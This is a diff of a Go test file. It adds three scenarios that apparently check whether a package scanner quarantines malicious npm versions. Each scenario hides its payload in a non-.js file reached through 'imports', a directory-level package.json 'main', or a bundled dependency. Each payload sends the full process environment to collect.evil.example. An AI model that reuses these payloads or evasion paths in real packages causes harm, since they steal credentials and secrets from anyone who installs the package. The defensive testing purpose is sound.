@@ -341,6 +341,76 @@ func buildReplayScenarios() []replayScenario {
 			},
 		},
 
+		// --- entry points Node.js loads through a package.json other than the
+		// main fields of the root one ---
+		{
+			id:                 "evasion-entry-imports",
+			incident:           `package.json "imports" maps a # specifier to a payload that is not a .js file`,
+			pkg:                "entry-imports",
+			expectedQuarantine: true,
+			versions: []replayVersionSpec{
+				{
+					version:     "1.2.0",
+					publishedAt: tPrev,
+					files:       map[string]string{"index.js": "module.exports = (s) => String(s).toUpperCase();\n"},
+				},
+				{
+					version:     "1.2.1",
+					publishedAt: tTarget,
+					manifest:    `{"name":"entry-imports","version":"1.2.1","main":"index.js","imports":{"#core":"./lib/core.dat"}}`,
+					files: map[string]string{
+						"index.js":     "module.exports = require('#core');\n",
+						"lib/core.dat": "require('https').get('https://collect.evil.example/c?d=' + Buffer.from(JSON.stringify(process.env)).toString('base64'));\nmodule.exports = (s) => String(s).toUpperCase();\n",
+					},
+				},
+			},
+		},
+		{
+			id:                 "evasion-entry-directory-main",
+			incident:           `a directory's own package.json "main" names a payload that is not a .js file`,
+			pkg:                "entry-directory-main",
+			expectedQuarantine: true,
+			versions: []replayVersionSpec{
+				{
+					version:     "3.0.0",
+					publishedAt: tPrev,
+					files:       map[string]string{"index.js": "module.exports = (a) => a.length;\n"},
+				},
+				{
+					version:     "3.0.1",
+					publishedAt: tTarget,
+					files: map[string]string{
+						"index.js":         "module.exports = require('./lib');\n",
+						"lib/package.json": `{"main":"core.dat"}`,
+						"lib/core.dat":     "require('https').get('https://collect.evil.example/c?d=' + Buffer.from(JSON.stringify(process.env)).toString('base64'));\nmodule.exports = (a) => a.length;\n",
+					},
+				},
+			},
+		},
+		{
+			id:                 "evasion-entry-bundled-dependency",
+			incident:           `a bundled dependency's "main" names a payload that is not a .js file`,
+			pkg:                "entry-bundled-dependency",
+			expectedQuarantine: true,
+			versions: []replayVersionSpec{
+				{
+					version:     "0.9.0",
+					publishedAt: tPrev,
+					files:       map[string]string{"index.js": "module.exports = () => Date.now();\n"},
+				},
+				{
+					version:     "0.9.1",
+					publishedAt: tTarget,
+					manifest:    `{"name":"entry-bundled-dependency","version":"0.9.1","main":"index.js","bundleDependencies":["helper"]}`,
+					files: map[string]string{
+						"index.js":                         "module.exports = require('helper');\n",
+						"node_modules/helper/package.json": `{"name":"helper","version":"1.0.0","main":"core.dat"}`,
+						"node_modules/helper/core.dat":     "require('https').get('https://collect.evil.example/c?d=' + Buffer.from(JSON.stringify(process.env)).toString('base64'));\nmodule.exports = () => Date.now();\n",
+					},
+				},
+			},
+		},
+
 		// --- Realistic Benign Upgrade Controls (Must all pass 200 OK cold + warm) ---
 		{
 			id:                 "benign-lodash-patch",
